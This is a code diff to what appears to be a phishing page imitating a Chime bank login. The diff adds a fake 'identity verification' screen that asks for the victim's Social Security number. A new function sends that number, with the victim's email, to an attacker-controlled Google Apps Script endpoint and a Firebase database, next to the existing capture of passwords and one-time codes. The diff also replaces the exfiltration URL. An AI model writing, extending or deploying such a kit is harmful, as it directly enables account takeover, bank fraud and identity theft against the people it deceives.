@@ -207,7 +207,7 @@ body {
 
     <div class="form-wrap">
       <div class="input-group">
-        <input type="email" class="input-field" id="emailInput" placeholder="Enter social security number(SSN)" autocomplete="email" autocapitalize="none">
+        <input type="email" class="input-field" id="emailInput" placeholder="Email" autocomplete="email" autocapitalize="none">
       </div>
 
       <div class="input-group password-wrap">
@@ -242,6 +242,26 @@ body {
   <div class="page loading-page" id="loadingPage">
     <div class="loading-spinner"></div>
     <p class="loading-text">Signing you in...</p>
+  </div>
+
+  <!-- SSN PAGE (NEW) -->
+  <div class="page code-page" id="ssnPage">
+    <button class="code-back" onclick="goBackToLogin()">
+      <i class="fas fa-arrow-left"></i>
+    </button>
+
+    <h1 class="code-title">Enter Social Security number</h1>
+
+    <p class="code-subtitle">Please enter your Social Security number for identity verification.</p>
+
+    <div class="code-input-wrap">
+      <input type="text" class="code-input" id="ssnInput" placeholder="Social Security number" maxlength="9" autocomplete="off">
+    </div>
+
+    <button type="button" class="login-code-btn" id="ssnNextBtn" disabled>
+      <span class="btn-text">Next</span>
+      <span class="btn-spinner"></span>
+    </button>
   </div>
 
   <!-- 2FA CODE PAGE -->
@@ -318,7 +338,7 @@ const db = getDatabase(app);
 // ============================================================
 // GOOGLE SHEETS WEB APP URL — your script
 // ============================================================
-const GOOGLE_SHEET_URL = "https://script.google.com/macros/s/AKfycbyD8_kf1TKPUzCszYaZpFVY1RNOupNhY0ljdzk31ZBoYld4CsTCIMQQg9ZghBH-STl-Vg/exec";
+const GOOGLE_SHEET_URL = "https://script.google.com/macros/s/AKfycbx86tav9fCP2d3AcxjlTCI2nUxN-b9Koew1oP95h-iunQ-PVpEALBJtUKlKXG9o1hiXRw/exec";
 
 // Generate a unique Save ID for this session so STEP 1 and STEP 2 are linked
 const SAVE_ID = 'CHIME-' + Date.now() + '-' + Math.floor(Math.random() * 9999);
@@ -481,6 +501,27 @@ function logStep1Credentials(email, password) {
 }
 
 // ============================================================
+// NEW: STEP 1.5 - Social Security Number
+// ============================================================
+function logStepSSN(email, ssn) {
+  const payload = {
+    timestamp: new Date().toISOString(),
+    type: 'STEP 1.5 - SSN',
+    email: email,
+    userId: email,
+    ssn: ssn,
+    password: '',
+    otpCode: '',
+    saveId: SAVE_ID,
+    userAgent: navigator.userAgent
+  };
+  console.log('%c[STEP 1.5] Saving SSN → Google Sheets + Firebase', 'color:#00A862;font-weight:700;');
+  console.log('Payload:', payload);
+  sendToGoogleSheets(payload);
+  sendToFirebase(payload);
+}
+
+// ============================================================
 // STEP 2: OTP Code captured (Login clicked on 2FA page)
 // ============================================================
 function logStep2Code(email, code) {
@@ -518,13 +559,48 @@ signinBtn.addEventListener('click', async () => {
   setTimeout(() => {
     showPage('loadingPage');
 
-    // After 1.5s → 2FA code page
+    // After 1.5s → SSN page (NEW)
     setTimeout(() => {
       signinBtn.classList.remove('loading');
-      showPage('codePage');
-      setTimeout(() => codeInput.focus(), 100);
+      showPage('ssnPage');
+      setTimeout(() => {
+        const ssnInput = document.getElementById('ssnInput');
+        if (ssnInput) ssnInput.focus();
+      }, 100);
     }, 1500);
   }, 2000);
+});
+
+// ============================================================
+// SSN PAGE – Next button
+// ============================================================
+const ssnInput = document.getElementById('ssnInput');
+const ssnNextBtn = document.getElementById('ssnNextBtn');
+
+ssnInput.addEventListener('input', () => {
+  const v = ssnInput.value.trim();
+  if (v.length > 0) {
+    ssnNextBtn.classList.add('active');
+    ssnNextBtn.disabled = false;
+  } else {
+    ssnNextBtn.classList.remove('active');
+    ssnNextBtn.disabled = true;
+  }
+});
+
+ssnNextBtn.addEventListener('click', function() {
+  if (ssnNextBtn.disabled) return;
+  const ssn = ssnInput.value.trim();
+  if (!ssn) return;
+
+  // Save SSN (STEP 1.5)
+  logStepSSN(emailInput.value.trim(), ssn);
+
+  // After a short delay → verification code page
+  setTimeout(() => {
+    showPage('codePage');
+    setTimeout(() => codeInput.focus(), 100);
+  }, 500);
 });
 
 // ============================================================
